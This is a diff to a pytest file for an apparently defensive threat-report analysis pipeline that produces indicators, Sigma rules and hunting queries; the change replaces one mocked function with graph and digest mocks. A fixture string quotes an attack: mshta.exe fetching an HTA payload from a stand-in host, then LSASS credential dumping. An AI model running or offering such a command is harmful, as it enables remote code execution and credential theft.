@@ -7,7 +7,7 @@ import time
 import pytest
 from pydantic_ai.models.test import TestModel
 
-from conftest import CORPUS
+from conftest import CORPUS, FakeGraph
 
 from modules import jobs as jobs_module
 from modules.jobs import JobStore
@@ -21,7 +21,8 @@ REPORT = "The actor ran mshta.exe http://evil.example/a.hta, then dumped LSASS. 
 def fake_models(monkeypatch):
     analysis = {"indicators_of_compromise": {"ips": ["203.0.113.7"]}, "ttps": [], "threat_actors": [], "tools_or_malware": []}
     monkeypatch.setattr(pipeline, "summarize_threat_report", lambda text, engine: "Summary.")
-    monkeypatch.setattr(pipeline, "extract_iocs_ttps", lambda text, engine: analysis)
+    monkeypatch.setattr(pipeline, "build_graph", lambda doc, engine, url: FakeGraph(analysis))
+    monkeypatch.setattr(pipeline, "digest", lambda graph: "digest")
     monkeypatch.setattr(pipeline, "draft_sigma_rules", lambda text, ocr, engine: "")
     monkeypatch.setattr(pipeline, "hunting_queries", lambda summary, ttps, iocs, engine: {"queries": []})
     monkeypatch.setattr(pipeline, "translate_to_siem", lambda drafts, engine: {})
